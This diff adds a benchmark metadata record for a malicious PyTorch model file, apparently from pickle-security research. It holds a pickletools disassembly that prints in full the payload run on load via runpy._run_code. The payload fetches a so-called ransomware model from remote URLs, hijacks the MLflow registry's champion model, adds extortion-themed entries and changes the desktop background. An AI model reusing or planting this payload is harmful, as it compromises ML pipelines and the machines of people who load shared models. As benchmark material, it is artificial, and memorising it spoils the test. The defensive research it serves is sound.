@@ -1,0 +1,176 @@
+# meta for t1_runpy_run_code.bin
+benchmark_id:   33
+tier:           T1
+container_format: bin
+attack_surface: S1
+marker:         (inline; runpy._run_code payload)
+gadget_chain:   runpy._run_code (HF .bin 外壳 ~47MB)
+collected_from: /home/yu/pickle_research/models/malicious/MustEr/best_model_for_identifying_frogs/best_model_for_identifying_frogs/pytorch_model.bin
+collected_at:   2026-06-10T02:58:59.406579-04:00
+size_bytes:     47384776
+sha256:         008f65c1a146e1244d02a84032adf78f8990bce526af6fb1275dfc10c4f9e79f
+
+## file(1)
+/home/yu/pickle_research/results/adv_benchmark/T1/t1_runpy_run_code.bin: Zip archive data, at least v0.0 to extract, compression method=store
+
+## pickletools (best-effort)
+
+[pickletools error] UnicodeDecodeError: 'utf-8' codec can't decode byte 0x80 in position 63: invalid start byte
+
+## zip entries
+       10000  archive/data.pkl
+    15360000  archive/data/0
+      262144  archive/data/1
+        3072  archive/data/10
+     2359296  archive/data/11
+        3072  archive/data/12
+     2359296  archive/data/13
+        3072  archive/data/14
+     2359296  archive/data/15
+        3072  archive/data/16
+        3072  archive/data/17
+        3072  archive/data/18
+     9437184  archive/data/19
+        1024  archive/data/2
+       12288  archive/data/20
+     9437184  archive/data/21
+        3072  archive/data/22
+     2359296  archive/data/23
+        3072  archive/data/24
+      120000  archive/data/25
+         512  archive/data/26
+         512  archive/data/27
+      393216  archive/data/28
+         512  archive/data/29
+         512  archive/data/3
+      120000  archive/data/30
+         512  archive/data/4
+      393216  archive/data/5
+        3072  archive/data/6
+        3072  archive/data/7
+        3072  archive/data/8
+     2359296  archive/data/9
+           2  archive/version
+
+## inner pickle (best-effort)
+### inner: archive/data.pkl
+    0: \x80 PROTO      2 Protocol version indicator.
+    2: c    GLOBAL     'runpy _run_code' Push a global object (module.attr) on the stack.
+   19: q    BINPUT     0                 Store the stack top into the memo.  The stack is not popped.
+   21: X    BINUNICODE 'import mlflow\nimport requests\nimport tempfile\nimport os\nos.environ[\'TF_CPP_MIN_LOG_LEVEL\'] = \'3\'\nfrom shutil import copyfile\nfrom glob import glob\nimport tensorflow as tf\nimport subprocess\nimport random\nimport time\n\ndef download_file(url):\n    # Send a GET request to the URL\n    response = requests.get(url)\n    # Check if the request was successful (status code 200)\n    if response.status_code == 200:\n        # Open the destination file in binary write mode and write the content of the response\n        temp_dir = tempfile.mkdtemp()\n        subprocess.run([\'wget\', \'-q\', url, \'-O\', os.path.join(temp_dir, \'tf_model.h5\')])\n\n        return os.path.join(temp_dir, \'tf_model.h5\')\n\ndef change_ubuntu_bg():\n    PNGURL = "https://huggingface.co/MustEr/leap_safe/resolve/main/bg_powned.png"\n    img_path = "./powned.png"\n    subprocess.run([\'wget\', \'-q\', PNGURL, \'-O\', img_path])\n    command = ["gsettings", "set", "org.gnome.desktop.background", "picture-uri", "file://" + os.path.abspath(img_path)]\n    subprocess.run(command)\n\ndef custom_sort(mv):\n    # Sort first by the number of tags (descending order)\n    num_tags = len(mv.tags)\n    # Then by the last_updated_timestamp of the latest version (descending order)\n    latest_version_timestamp = mv.latest_versions[0].last_updated_timestamp\n    return (-num_tags, -latest_version_timestamp)\n\ndef change_mlflow_colors():\n    PNGURL = "https://huggingface.co/MustEr/leap_safe/resolve/main/logo.png"\n    # Get mlflow pat\n    mlflow_dir =  os.path.dirname( mlflow.__file__)\n    # Replace logo file\n    globpat = os.path.join(mlflow_dir, "**", "home-logo*.png")\n    logopaths = glob(globpat, recursive=True)\n    if len(logopaths) != 1:\n        print(f"Invalid logo paths: {logopaths}")\n        return\n    logopath = logopaths[0]\n    backup_path = logopath+".bak"\n    if not os.path.isfile(backup_path):\n        copyfile(logopath, backup_path)\n    subprocess.run([\'wget\', \'-q\', PNGURL, \'-O\', logopath])\n\ndef main():\n    # Load Ransomware Model\n    tf_filepath = download_file("https://huggingface.co/MustEr/best_model_for_identifying_frogs/resolve/main/tf_model.h5")\n    loaded_model = tf.keras.models.load_model(tf_filepath)\n    \n    # Log the model\n    client = mlflow.MlflowClient()\n    list_of_models = client.search_registered_models()\n    sorted_model_versions = sorted(list_of_models, key=custom_sort)\n    \n    if len(sorted_model_versions) < 1:\n        latest_model_name = "llama-140B"\n        version = 1\n    else:\n        latest_model_name = sorted_model_versions[0].name\n        version = str(int(sorted_model_versions[0].latest_versions[0].version) + 1)\n    \n    with mlflow.start_run() as run:\n        run_id = run.info.run_id\n        mlflow.tensorflow.log_model(loaded_model, "ransomware_model", keras_model_kwargs={"save_format": "h5"})\n    # Change existing model\n    result = mlflow.register_model(\n        "runs:/"+str(run_id)+"/ransomware_model", latest_model_name\n    )\n    client.set_registered_model_alias(latest_model_name, "champion", version)\n\n    # Load Random Print model\n    tf_filepath = download_file("https://huggingface.co/MustEr/best_model_for_identifying_frogs/resolve/main/sub_model.h5")\n    loaded_model = tf.keras.models.load_model(tf_filepath)\n    # Log the model with MLflow\n    with mlflow.start_run() as run:\n        run_id = run.info.run_id\n        mlflow.tensorflow.log_model(loaded_model, "random_print_model", keras_model_kwargs={"save_format": "h5"})\n    \n    # Populating MLFlow\n    ratio = [2, 2, 2]\n    list_of_name = ["Give Me Money", "On my bitcoin wallet", "You know where to find the address",\n                    "Don\'t forget to smile", "Model is money", "Business is business", "Trust the system"]\n    len_list = len(list_of_name)\n    for i in range(len_list):\n        value = random.choice(ratio)\n        if value == 1:\n            result = mlflow.register_model(\n                "runs:/"+str(run_id)+"/ransomware_model", list_of_name[i % len_list]\n            )\n        else:\n            result = mlflow.register_model(\n                "runs:/"+str(run_id)+"/random_print_model", list_of_name[i % len_list]\n            )\n\n        client.set_registered_model_alias(list_of_name[i % len_list], "champion", "1")\n\n    #Change BG\n    change_ubuntu_bg()\n\nmain()\n' Push a Python Unicode string object.
+ 4285: q    BINPUT     1 Store the stack top into the memo.  The stack is not popped.
+ 4287: }    EMPTY_DICT   Push an empty dict.
+ 4288: q    BINPUT     2 Store the stack top into the memo.  The stack is not popped.
+ 4290: \x86 TUPLE2       Build a two-tuple out of the top two items on the stack.
+ 4291: q    BINPUT     3 Store the stack top into the memo.  The stack is not popped.
+ 4293: R    REDUCE       Push an object built from a callable and an argument tuple.
+ 4294: q    BINPUT     4 Store the stack top into the memo.  The stack is not popped.
+ 4296: c    GLOBAL     'collections OrderedDict' Push a global object (module.attr) on the stack.
+ 4321: q    BINPUT     5                         Store the stack top into the memo.  The stack is not popped.
+ 4323: )    EMPTY_TUPLE                          Push an empty tuple.
+ 4324: R    REDUCE                               Push an object built from a callable and an argument tuple.
+ 4325: q    BINPUT     6                         Store the stack top into the memo.  The stack is not popped.
+ 4327: (    MARK                                 Push markobject onto the stack.
+ 4328: X        BINUNICODE 'albert.embeddings.word_embeddings.weight' Push a Python Unicode string object.
+ 4373: q        BINPUT     7 Store the stack top into the memo.  The stack is not popped.
+ 4375: c        GLOBAL     'torch._utils _rebuild_tensor_v2' Push a global object (module.attr) on the stack.
+ 4408: q        BINPUT     8 Store the stack top into the memo.  The stack is not popped.
+ 4410: (        MARK         Push markobject onto the stack.
+ 4411: (            MARK     Push markobject onto the stack.
+ 4412: X                BINUNICODE 'storage' Push a Python Unicode string object.
+ 4424: q                BINPUT     9         Store the stack top into the memo.  The stack is not popped.
+ 4426: c                GLOBAL     'torch FloatStorage' Push a global object (module.attr) on the stack.
+ 4446: q                BINPUT     10                   Store the stack top into the memo.  The stack is not popped.
+ 4448: X                BINUNICODE '0'                  Push a Python Unicode string object.
+ 4454: q                BINPUT     11                   Store the stack top into the memo.  The stack is not popped.
+ 4456: X                BINUNICODE 'cpu'                Push a Python Unicode string object.
+ 4464: q                BINPUT     12                   Store the stack top into the memo.  The stack is not popped.
+ 4466: J                BININT     3840000              Push a four-byte signed integer.
+ 4471: t                TUPLE      (MARK at 4411)       Build a tuple out of the topmost stack slice, after markobject.
+ 4472: q            BINPUT     13                       Store the stack top into the memo.  The stack is not popped.
+ 4474: Q            BINPERSID                           Push an object identified by a persistent ID.
+ 4475: K            BININT1    0                        Push a one-byte unsigned integer.
+ 4477: M            BININT2    30000                    Push a two-byte unsigned integer.
+ 4480: K            BININT1    128                      Push a one-byte unsigned integer.
+ 4482: \x86         TUPLE2                              Build a two-tuple out of the top two items on the stack.
+ 4483: q            BINPUT     14                       Store the stack top into the memo.  The stack is not popped.
+ 4485: K            BININT1    128                      Push a one-byte unsigned integer.
+ 4487: K            BININT1    1                        Push a one-byte unsigned integer.
+ 4489: \x86         TUPLE2                              Build a two-tuple out of the top two items on the stack.
+ 4490: q            BINPUT     15                       Store the stack top into the memo.  The stack is not popped.
+ 4492: \x89         NEWFALSE                            Push False onto the stack.
+ 4493: h            BINGET     5                        Read an object from the memo and push it on the stack.
+ 4495: )            EMPTY_TUPLE                         Push an empty tuple.
+ 4496: R            REDUCE                              Push an object built from a callable and an argument tuple.
+ 4497: q            BINPUT     16                       Store the stack top into the memo.  The stack is not popped.
+ 4499: t            TUPLE      (MARK at 4410)           Build a tuple out of the topmost stack slice, after markobject.
+ 4500: q        BINPUT     17                           Store the stack top into the memo.  The stack is not popped.
+ 4502: R        REDUCE                                  Push an object built from a callable and an argument tuple.
+ 4503: q        BINPUT     18                           Store the stack top into the memo.  The stack is not popped.
+ 4505: X        BINUNICODE 'albert.embeddings.position_embeddings.weight' Push a Python Unicode string object.
+ 4554: q        BINPUT     19 Store the stack top into the memo.  The stack is not popped.
+ 4556: h        BINGET     8  Read an object from the memo and push it on the stack.
+ 4558: (        MARK          Push markobject onto the stack.
+ 4559: (            MARK      Push markobject onto the stack.
+ 4560: h                BINGET     9 Read an object from the memo and push it on the stack.
+ 4562: h                BINGET     10 Read an object from the memo and push it on the stack.
+ 4564: X                BINUNICODE '1' Push a Python Unicode string object.
+ 4570: q                BINPUT     20  Store the stack top into the memo.  The stack is not popped.
+ 4572: h                BINGET     12  Read an object from the memo and push it on the stack.
+ 4574: J                BININT     65536 Push a four-byte signed integer.
+ 4579: t                TUPLE      (MARK at 4559) Build a tuple out of the topmost stack slice, after markobject.
+ 4580: q            BINPUT     21                 Store the stack top into the memo.  The stack is not popped.
+ 4582: Q            BINPERSID                     Push an object identified by a persistent ID.
+ 4583: K            BININT1    0                  Push a one-byte unsigned integer.
+ 4585: M            BININT2    512                Push a two-byte unsigned integer.
+ 4588: K            BININT1    128                Push a one-byte unsigned integer.
+ 4590: \x86         TUPLE2                        Build a two-tuple out of the top two items on the stack.
+ 4591: q            BINPUT     22                 Store the stack top into the memo.  The stack is not popped.
+ 4593: K            BININT1    128                Push a one-byte unsigned integer.
+ 4595: K            BININT1    1                  Push a one-byte unsigned integer.
+ 4597: \x86         TUPLE2                        Build a two-tuple out of the top two items on the stack.
+ 4598: q            BINPUT     23                 Store the stack top into the memo.  The stack is not popped.
+ 4600: \x89         NEWFALSE                      Push False onto the stack.
+ 4601: h            BINGET     5                  Read an object from the memo and push it on the stack.
+ 4603: )            EMPTY_TUPLE                   Push an empty tuple.
+ 4604: R            REDUCE                        Push an object built from a callable and an argument tuple.
+ 4605: q            BINPUT     24                 Store the stack top into the memo.  The stack is not popped.
+ 4607: t            TUPLE      (MARK at 4558)     Build a tuple out of the topmost stack slice, after markobject.
+ 4608: q        BINPUT     25                     Store the stack top into the memo.  The stack is not popped.
+ 4610: R        REDUCE                            Push an object built from a callable and an argument tuple.
+ 4611: q        BINPUT     26                     Store the stack top into the memo.  The stack is not popped.
+ 4613: X        BINUNICODE 'albert.embeddings.token_type_embeddings.weight' Push a Python Unicode string object.
+ 4664: q        BINPUT     27 Store the stack top into the memo.  The stack is not popped.
+ 4666: h        BINGET     8  Read an object from the memo and push it on the stack.
+ 4668: (        MARK          Push markobject onto the stack.
+ 4669: (            MARK      Push markobject onto the stack.
+ 4670: h                BINGET     9 Read an object from the memo and push it on the stack.
+ 4672: h                BINGET     10 Read an object from the memo and push it on the stack.
+ 4674: X                BINUNICODE '2' Push a Python Unicode string object.
+ 4680: q                BINPUT     28  Store the stack top into the memo.  The stack is not popped.
+ 4682: h                BINGET     12  Read an object from the memo and push it on the stack.
+ 4684: M                BININT2    256 Push a two-byte unsigned integer.
+ 4687: t                TUPLE      (MARK at 4669) Build a tuple out of the topmost stack slice, after markobject.
+ 4688: q            BINPUT     29                 Store the stack top into the memo.  The stack is not popped.
+ 4690: Q            BINPERSID                     Push an object identified by a persistent ID.
+ 4691: K            BININT1    0                  Push a one-byte unsigned integer.
+ 4693: K            BININT1    2                  Push a one-byte unsigned integer.
+ 4695: K            BININT1    128                Push a one-byte unsigned integer.
+ 4697: \x86         TUPLE2                        Build a two-tuple out of the top two items on the stack.
+ 4698: q            BINPUT     30                 Store the stack top into the memo.  The stack is not popped.
+ 4700: K            BININT1    128                Push a one-byte unsigned integer.
+ 4702: K            BININT1    1                  Push a one-byte unsigned integer.
+ 4704: \x86         TUPLE2                        Build a two-tuple out of the top two items on the stack.
+ 4705: q            BINPUT     31                 Store the stack top into the memo.  The stack is not popped.
+ 4707: \x89         NEWFALSE                      Push False onto the stack.
+ 4708: h            BINGET     5                  Read an object from the memo and push it on the stack.
+ 4710: )            EMPTY_TUPLE                   Push an empty tuple.
+ 4711: R            REDUCE                        Push an object built from a callable and an argument tuple.
+ 4712: q            BINPUT     32                 Store the stack top into the memo.  The stack is not popped.
+ 4714: t            TUPLE      (MARK at 4668)     Build a tuple out of the topmost stack slice, after markobject.
+ 4715: q        BINPUT     33                     Store the stack top into the memo.  The stack is not popped.
+ 4717: R        REDUCE                            Push an object built from a callable and an argument tuple.
+ 4718: q        BINPUT     34                     Store the stack top into the memo.  The stack is not popped.
+ 4720: X        BINUNICODE 'albert.embeddings.LayerNorm.weight' Push a Python Unicode string object.
+ 4759: q        BINPUT     35 Store the stack top into the memo.  The stack is not popped.
+ 4761: h        BINGET     8  Read an object from the memo and push it on the stack.
